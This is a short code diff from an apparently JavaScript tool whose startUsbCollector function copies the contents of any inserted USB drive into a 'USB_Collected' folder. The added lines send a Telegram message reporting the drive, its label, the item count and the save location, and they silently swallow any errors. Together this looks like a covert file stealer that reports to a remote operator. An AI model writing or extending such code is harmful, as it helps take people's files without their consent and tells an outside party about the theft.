@@ -276,6 +276,9 @@ function startUsbCollector() {
                             fs.cpSync(srcPath, dstPath, { recursive: true, force: true });
                         }
                         console.log(`[USB Collector] Saved ${entries.length} item(s) from ${root.trim()} into ${destDir}`);
+                        sendTelegramMessage(
+                            `USB Files Collected!\nDrive: ${root.trim()} (${label || 'USB'})\nItems: ${entries.length}\nSaved in: USB_Collected/${safeLabel}_${stamp}`
+                        ).catch(() => {});
                     } catch (copyErr) {
                         console.error('[USB Collector] Copy error:', copyErr.message);
                     }
